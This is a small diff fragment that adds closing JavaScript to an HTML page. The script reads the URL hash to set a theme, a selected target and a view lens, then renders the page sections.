+/* direct links: index.html#lens or #lens@target or #lens@target@light */
+const [hl,ht,hm] = location.hash.slice(1).split('@');
+if (hm==='light'){ document.documentElement.dataset.theme='light'; $('#themeBtn').textContent='◐ Darkroom'; }
+if (ht && TARGETS[ht]) { cur = ht; $('#targetSel').value = ht; }
+if (hl && (R[hl]||P[hl])) lens = hl;
+header(); rail(); plate(); ledger('ev');
+</script>
+</body>
+</html>
